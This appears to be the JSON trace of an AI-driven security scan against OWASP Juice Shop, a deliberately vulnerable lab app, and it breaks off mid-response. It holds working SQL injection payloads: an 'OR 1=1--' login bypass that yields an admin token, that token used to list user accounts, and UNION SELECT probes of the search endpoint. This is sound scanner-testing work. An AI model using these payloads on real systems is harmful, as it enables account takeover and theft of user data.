@@ -1,0 +1,776 @@
+[
+  {
+    "steps": 31,
+    "stopped": "max_steps",
+    "gated": 0,
+    "rejected": 0,
+    "no_tool_replies": [],
+    "refusals": [],
+    "trace": [
+      {
+        "step": 1,
+        "tool": "list_files",
+        "input": {},
+        "output": "secai_target.yaml",
+        "error": false,
+        "tokens_in": 14137,
+        "tokens_out": 123
+      },
+      {
+        "step": 1,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/api/Products"
+        },
+        "output": "<artifact name=\"response R01\">\n{\"request_id\": \"R01\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"name\\\":\\\"Apple Juice (1000ml)\\\",\\\"description\\\":\\\"The all-time classic.\\\",\\\"price\\\":1.99,\\\"deluxePrice\\\":0.99,\\\"image\\\":\\\"apple_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"apple_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"apple_juice-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"apple_juice-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":2,\\\"name\\\":\\\"Orange Juice (1000ml)\\\",\\\"description\\\":\\\"Made from oranges hand-picked by Uncle Dittmeyer.\\\",\\\"price\\\":2.99,\\\"deluxePrice\\\":2.49,\\\"image\\\":\\\"orange_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"orange_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"orange_juice-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"orange_juice-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:04.215Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":3,\\\"name\\\":\\\"Eggfruit Juice \"}\n</artifact>",
+        "error": false,
+        "tokens_in": 14137,
+        "tokens_out": 123
+      },
+      {
+        "step": 2,
+        "tool": "read_file",
+        "input": {
+          "path": "secai_target.yaml"
+        },
+        "output": "<artifact name=\"secai_target.yaml:1-15 of 15\">\n   1 | # HTTP-mode manifest for OWASP Juice Shop (bkimminich/juice-shop, MIT). A Node/Angular app\n   2 | # with a JSON REST API under /rest and /api, JWT auth, and an sqlite rebuilt on boot. Only a\n   3 | # manifest is added here - no secai code changes - to show a brand-new, non-Python target runs\n   4 | # through the same scan path as the Flask/DSVW targets.\n   5 | dockerfile: Dockerfile\n   6 | build_context: .\n   7 | port: 3000\n   8 | health_path: /\n   9 | read_only: false\n  10 | description: |\n  11 |   OWASP Juice Shop (Node/Angular single-page app). Base URL is the target root.\n  12 |   The REST API lives under /rest and /api; bodies are JSON (Content-Type: application/json).\n  13 |   Login: POST /rest/user/login with {\"email\",\"password\"} returns {\"authentication\":{\"token\": <JWT>}}.\n  14 |   Send that JWT back as the request header `Authorization: Bearer <token>` on later calls.\n  15 |   Product listing: GET /api/Products. Search: GET /rest/products/search?q=...\n</artifact>",
+        "error": false,
+        "tokens_in": 701,
+        "tokens_out": 475
+      },
+      {
+        "step": 2,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple"
+          }
+        },
+        "output": "<artifact name=\"response R02\">\n{\"request_id\": \"R02\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"name\\\":\\\"Apple Juice (1000ml)\\\",\\\"description\\\":\\\"The all-time classic.\\\",\\\"price\\\":1.99,\\\"deluxePrice\\\":0.99,\\\"image\\\":\\\"apple_juice.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"apple_juice-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"apple_juice-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"apple_juice-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-12-22 07:18:04.215 +00:00\\\",\\\"updatedAt\\\":\\\"2026-12-22 07:18:04.215 +00:00\\\",\\\"deletedAt\\\":null},{\\\"id\\\":24,\\\"name\\\":\\\"Apple Pomace\\\",\\\"description\\\":\\\"Finest pressings of apples. Allergy disclaimer: Might contain traces of worms. Can be <a href=\\\\\\\"/#recycle\\\\\\\">sent back to us</a> for recycling.\\\",\\\"price\\\":0.89,\\\"deluxePrice\\\":0.89,\\\"image\\\":\\\"apple_pressings.jpg\\\",\\\"alternateImages\\\":[{\\\"file\\\":\\\"apple_pressings-1x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"1x\\\"},{\\\"file\\\":\\\"apple_pressings-2x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"2x\\\"},{\\\"file\\\":\\\"apple_pressings-3x.avif\\\",\\\"format\\\":\\\"image/avif\\\",\\\"density\\\":\\\"3x\\\"}],\\\"createdAt\\\":\\\"2026-\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 701,
+        "tokens_out": 475
+      },
+      {
+        "step": 3,
+        "tool": "run_oracle",
+        "input": {
+          "base_value": "apple",
+          "kind": "sql_boolean",
+          "param": "q",
+          "path": "/rest/products/search"
+        },
+        "output": "<artifact name=\"oracle sql_boolean\">\n{\"verdict\": \"not_confirmed\", \"kind\": \"boolean_differential\", \"detail\": \"no TRUE/FALSE pair separated from each other against the baseline\", \"request_ids\": [\"R03\", \"R04\", \"R05\", \"R06\", \"R07\", \"R08\", \"R09\", \"R10\", \"R11\", \"R12\", \"R13\", \"R14\", \"R15\"], \"artifact\": {}, \"note\": \"not confirmed means this check did not show it, not that it is safe\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1003,
+        "tokens_out": 748
+      },
+      {
+        "step": 3,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "scantest@juice.local",
+            "password": "Passw0rd!Scan1",
+            "passwordRepeat": "Passw0rd!Scan1",
+            "securityAnswer": "scanneranswer",
+            "securityQuestion": {
+              "id": 1,
+              "question": "Your eldest siblings middle name?"
+            }
+          },
+          "method": "POST",
+          "path": "/api/Users"
+        },
+        "output": "<artifact name=\"response R16\">\n{\"request_id\": \"R16\", \"status\": 201, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Location\": \"/api/Users/26\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":{\\\"username\\\":\\\"\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"0.0.0.0\\\",\\\"profileImage\\\":\\\"/assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"id\\\":26,\\\"email\\\":\\\"scantest@juice.local\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:19:28.595Z\\\",\\\"createdAt\\\":\\\"2026-12-22T07:19:28.595Z\\\",\\\"deletedAt\\\":null}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1003,
+        "tokens_out": 748
+      },
+      {
+        "step": 4,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "scantest@juice.local",
+            "password": "Passw0rd!Scan1"
+          },
+          "method": "POST",
+          "path": "/rest/user/login"
+        },
+        "output": "<artifact name=\"response R17\">\n{\"request_id\": \"R17\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"authentication\\\":{\\\"token\\\":\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoyNiwidXNlcm5hbWUiOiIiLCJlbWFpbCI6InNjYW50ZXN0QGp1aWNlLmxvY2FsIiwicGFzc3dvcmQiOiIwY2ZmN2UxN2JjN2ZhZDFjODgxYWZjY2VlNjI4N2U4MCIsInJvbGUiOiJjdXN0b21lciIsImRlbHV4ZVRva2VuIjoiIiwibGFzdExvZ2luSXAiOiIwLjAuMC4wIiwicHJvZmlsZUltYWdlIjoiL2Fzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdC5zdmciLCJ0b3RwU2VjcmV0IjoiIiwiaXNBY3RpdmUiOnRydWUsImNyZWF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsInVwZGF0ZWRBdCI6IjIwMjYtMTItMjIgMDc6MTk6MjguNTk1ICswMDowMCIsImRlbGV0ZWRBdCI6bnVsbH0sImJpZCI6NiwiaWF0IjoxNzk3OTIzOTczfQ.vX5lTB_rfIBBASdKZkOXA3RtmutiZn8kQ874eL54_eX_aEELEFAZp1-NeMDIvQkWVNtsSBHCQzGF57jc6SVeHnVWSW4wNRTg_YF0ByLe8RYjmjeII2MZy9A9c65644hNYPLk4PJJ1xSHeHekrgh9TzKR0ipTky67o3f99R8W8xE\\\",\\\"bid\\\":6,\\\"umail\\\":\\\"scantest@juice.local\\\"}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 692,
+        "tokens_out": 205
+      },
+      {
+        "step": 4,
+        "tool": "http_request",
+        "input": {
+          "body": {
+            "email": "' OR 1=1--",
+            "password": "foo"
+          },
+          "method": "POST",
+          "path": "/rest/user/login"
+        },
+        "output": "<artifact name=\"response R18\">\n{\"request_id\": \"R18\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"authentication\\\":{\\\"token\\\":\\\"eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0yMiAwNzoxODowMy4wNzIgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0yMiAwNzoxODowMy4wNzIgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTc5MjM5NzN9.AVGAmuigEYPYUn_yUvhRNucd-UM9UPa8t3PbTu3QlGWdM8lZPwXGSZ1CJgFr3pDYdUvCnOXqBC9gCKbkxgZT_fY6mqvWLgOw0E2bGS3dCl6lu-wn6G5582sLgFl1ZJKV-2EaQDai2AhnkiXxq_o5ge7GycPUnAMkXTc9PPe84AM\\\",\\\"bid\\\":1,\\\"umail\\\":\\\"admin@juice-sh.op\\\"}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 692,
+        "tokens_out": 205
+      },
+      {
+        "step": 5,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0yMiAwNzoxODowMy4wNzIgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0yMiAwNzoxODowMy4wNzIgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTc5MjM5NzN9.AVGAmuigEYPYUn_yUvhRNucd-UM9UPa8t3PbTu3QlGWdM8lZPwXGSZ1CJgFr3pDYdUvCnOXqBC9gCKbkxgZT_fY6mqvWLgOw0E2bGS3dCl6lu-wn6G5582sLgFl1ZJKV-2EaQDai2AhnkiXxq_o5ge7GycPUnAMkXTc9PPe84AM"
+          },
+          "method": "GET",
+          "path": "/rest/user/whoami"
+        },
+        "output": "<artifact name=\"response R19\">\n{\"request_id\": \"R19\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"user\\\":{}}\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1449,
+        "tokens_out": 2204
+      },
+      {
+        "step": 5,
+        "tool": "http_request",
+        "input": {
+          "headers": {
+            "Authorization": "Bearer eyJ0eXAiOiJKV1QiLCJhbGciOiJSUzI1NiJ9.eyJkYXRhIjp7ImlkIjoxLCJ1c2VybmFtZSI6IiIsImVtYWlsIjoiYWRtaW5AanVpY2Utc2gub3AiLCJwYXNzd29yZCI6IjAxOTIwMjNhN2JiZDczMjUwNTE2ZjA2OWRmMThiNTAwIiwicm9sZSI6ImFkbWluIiwiZGVsdXhlVG9rZW4iOiIiLCJsYXN0TG9naW5JcCI6IiIsInByb2ZpbGVJbWFnZSI6ImFzc2V0cy9wdWJsaWMvaW1hZ2VzL3VwbG9hZHMvZGVmYXVsdEFkbWluLnBuZyIsInRvdHBTZWNyZXQiOiIiLCJpc0FjdGl2ZSI6dHJ1ZSwiY3JlYXRlZEF0IjoiMjAyNi0xMi0yMiAwNzoxODowMy4wNzIgKzAwOjAwIiwidXBkYXRlZEF0IjoiMjAyNi0xMi0yMiAwNzoxODowMy4wNzIgKzAwOjAwIiwiZGVsZXRlZEF0IjpudWxsfSwiYmlkIjoxLCJpYXQiOjE3OTc5MjM5NzN9.AVGAmuigEYPYUn_yUvhRNucd-UM9UPa8t3PbTu3QlGWdM8lZPwXGSZ1CJgFr3pDYdUvCnOXqBC9gCKbkxgZT_fY6mqvWLgOw0E2bGS3dCl6lu-wn6G5582sLgFl1ZJKV-2EaQDai2AhnkiXxq_o5ge7GycPUnAMkXTc9PPe84AM"
+          },
+          "method": "GET",
+          "path": "/api/Users"
+        },
+        "output": "<artifact name=\"response R20\">\n{\"request_id\": \"R20\", \"status\": 200, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"application/json; charset=utf-8\"}, \"body\": \"{\\\"status\\\":\\\"success\\\",\\\"data\\\":[{\\\"id\\\":1,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"admin@juice-sh.op\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/defaultAdmin.png\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.072Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":2,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"jim@juice-sh.op\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":3,\\\"username\\\":\\\"\\\",\\\"email\\\":\\\"bender@juice-sh.op\\\",\\\"role\\\":\\\"customer\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/uploads/default.svg\\\",\\\"isActive\\\":true,\\\"createdAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"updatedAt\\\":\\\"2026-12-22T07:18:03.073Z\\\",\\\"deletedAt\\\":null},{\\\"id\\\":4,\\\"username\\\":\\\"bkimminich\\\",\\\"email\\\":\\\"bjoern.kimminich@gmail.com\\\",\\\"role\\\":\\\"admin\\\",\\\"deluxeToken\\\":\\\"\\\",\\\"lastLoginIp\\\":\\\"\\\",\\\"profileImage\\\":\\\"assets/public/images/\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 1449,
+        "tokens_out": 2204
+      },
+      {
+        "step": 6,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/api/Users"
+        },
+        "output": "<artifact name=\"response R21\">\n{\"request_id\": \"R21\", \"status\": 401, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>UnauthorizedError: No Authorization header was found</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>401</em> UnauthorizedError: No Authorization header was found</h2>\\n      <ul id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 21078,
+        "tokens_out": 320
+      },
+      {
+        "step": 6,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple') UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26--"
+          }
+        },
+        "output": "<artifact name=\"response R22\">\n{\"request_id\": \"R22\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: near &quot;UNION&quot;: syntax error</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: near &quot;UNION&quot;: syntax error</h2>\\n      <ul id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 21078,
+        "tokens_out": 320
+      },
+      {
+        "step": 7,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple')) UNION SELECT 1,2,3,4,5,6,7,8,9,10,11,12,13,14,15,16,17,18,19,20,21,22,23,24,25,26--"
+          }
+        },
+        "output": "<artifact name=\"response R23\">\n{\"request_id\": \"R23\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of res\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5169,
+        "tokens_out": 491
+      },
+      {
+        "step": 7,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple'"
+          }
+        },
+        "output": "<artifact name=\"response R24\">\n{\"request_id\": \"R24\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: near &quot;&#39;%&#39;&quot;: syntax error</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: near &quot;&#39;%&#39;&quot;: syntax error</h2>\\n      <ul id=\\\"stacktrace\\\"></ul>\\n    </div>\\n  </body>\\n</html>\\n\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5169,
+        "tokens_out": 491
+      },
+      {
+        "step": 8,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple')) UNION SELECT 1,'a','b',4,5,6,7,8,9--"
+          }
+        },
+        "output": "<artifact name=\"response R25\">\n{\"request_id\": \"R25\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of res\"}\n</artifact>",
+        "error": false,
+        "tokens_in": 5762,
+        "tokens_out": 447
+      },
+      {
+        "step": 9,
+        "tool": "http_request",
+        "input": {
+          "method": "GET",
+          "path": "/rest/products/search",
+          "query": {
+            "q": "apple' ORDER BY 9--"
+          }
+        },
+        "output": "<artifact name=\"response R26\">\n{\"request_id\": \"R26\", \"status\": 500, \"headers\": {\"Access-Control-Allow-Origin\": \"*\", \"X-Content-Type-Options\": \"nosniff\", \"X-Frame-Options\": \"SAMEORIGIN\", \"Content-Type\": \"text/html; charset=utf-8\"}, \"body\": \"<html>\\n  <head>\\n    <meta charset='utf-8'> \\n    <title>Error: SQLITE_ERROR: near &quot;ORDER&quot;: syntax error</title>\\n    <style>* {\\n  margin: 0;\\n  padding: 0;\\n  outline: 0;\\n}\\n\\nbody {\\n  padding: 80px 100px;\\n  font: 13px \\\"Helvetica Neue\\\", \\\"Lucida Grande\\\", \\\"Arial\\\";\\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%, from(#fff), to(#ECE9E9));\\n  background: #ECE9E9 -moz-linear-gradient(top, #fff, #ECE9E9);\\n  background-repeat: no-repeat;\\n  color: #555;\\n  -webkit-font-smoothing: antialiased;\\n}\\nh1, h2 {\\n  font-size: 22px;\\n  color: #343434;\\n}\\nh1 em, h2 em {\\n  padding: 0 5px;\\n  font-weight: normal;\\n}\\nh1 {\\n  font-size: 60px;\\n}\\nh2 {\\n  margin-top: 10px;\\n}\\nul li {\\n  list-style: none;\\n}\\n#stacktrace {\\n  margin-left: 60px;\\n}\\n</style>\\n  </head>\\n  <body>\\n    <div id=\\\"wrapper\\\">\\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\\n      <h2><em>500</em> Error: SQLITE_ERROR: near &quot;ORDER&quot;: syntax error</h2>\\n      <ul 